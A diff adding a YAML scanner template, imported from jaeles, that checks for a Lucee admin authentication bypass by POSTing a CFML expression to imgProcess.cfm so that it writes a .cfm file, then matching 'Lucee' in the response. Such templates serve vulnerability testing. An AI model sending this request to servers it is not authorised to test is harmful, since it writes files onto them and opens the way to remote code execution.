@@ -1,0 +1,27 @@
+id: jaeles-coldfusion-lucee-auth-bypass
+name: Adobe ColdFusion Lucee Auth Bypass
+severity: high
+tags:
+- common
+- jaeles
+references:
+- https://github.com/httpvoid/writeups/blob/main/Apple-RCE.md
+info:
+  imported-from: jaeles
+requests:
+- method: POST
+  path:
+  - /lucee/admin/imgProcess.cfm?file=filename.cfm
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+    Content-Type: application/x-www-form-urlencoded
+  body: imgSrcsss="#stText.Buttons.save#"
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - -lucee-icon
+  - type: word
+    words:
+    - Lucee
